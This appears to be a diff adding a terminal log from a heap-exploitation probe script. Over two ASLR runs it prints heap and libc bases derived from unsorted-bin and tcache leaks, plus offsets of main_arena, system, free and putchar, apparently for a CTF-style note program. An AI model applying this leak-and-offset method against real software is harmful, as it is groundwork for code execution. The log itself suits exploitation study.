@@ -1,0 +1,42 @@
+$ cd _exp2_work/2b_design/src/exp
+$ python3 probe_offsets.py
+===== run 1 =====
+pid = 6000
+notes[0] size=0x4f0 data=0x11cfd2a0
+notes[1] size=0x18 data=0x11cfd7a0
+notes[2] size=0x18 data=0x11cfd7c0
+notes[3] size=0x18 data=0x11cfd7e0
+unsorted bin fd=0x7dfee561ace0 bk=0x7dfee561ace0
+tcache tail C: fd=0x11cfd key=0xbf1659d30809134d
+maps: heap_base=0x11cfd000 libc_base=0x7dfee5400000
+A data - heap = 0x2a0
+B data - heap = 0x7a0
+C data - heap = 0x7c0
+D data - heap = 0x7e0
+heap_base from leak (fd<<12) = 0x11cfd000 (match=True)
+tcache key - heap = 0xbf1659d2f639434d (random tcache_key, not a pointer)
+unsorted fd - libc_base = 0x21ace0
+main_arena offset = 0x21ac80
+libc system   off = 0x50d70
+libc free     off = 0xa53a0
+libc putchar  off = 0x82940
+===== run 2 (ASLR: different heap/libc base, different tcache key) =====
+pid = 6001
+notes[0] size=0x4f0 data=0x42272a0
+notes[1] size=0x18 data=0x42277a0
+notes[2] size=0x18 data=0x42277c0
+notes[3] size=0x18 data=0x42277e0
+unsorted bin fd=0x7413db81ace0 bk=0x7413db81ace0
+tcache tail C: fd=0x4227 key=0xafcf7e61486a8e06
+maps: heap_base=0x4227000 libc_base=0x7413db600000
+A data - heap = 0x2a0
+B data - heap = 0x7a0
+C data - heap = 0x7c0
+D data - heap = 0x7e0
+heap_base from leak (fd<<12) = 0x4227000 (match=True)
+tcache key - heap = 0xafcf7e6144481e06 (random tcache_key, not a pointer)
+unsorted fd - libc_base = 0x21ace0
+main_arena offset = 0x21ac80
+libc system   off = 0x50d70
+libc free     off = 0xa53a0
+libc putchar  off = 0x82940
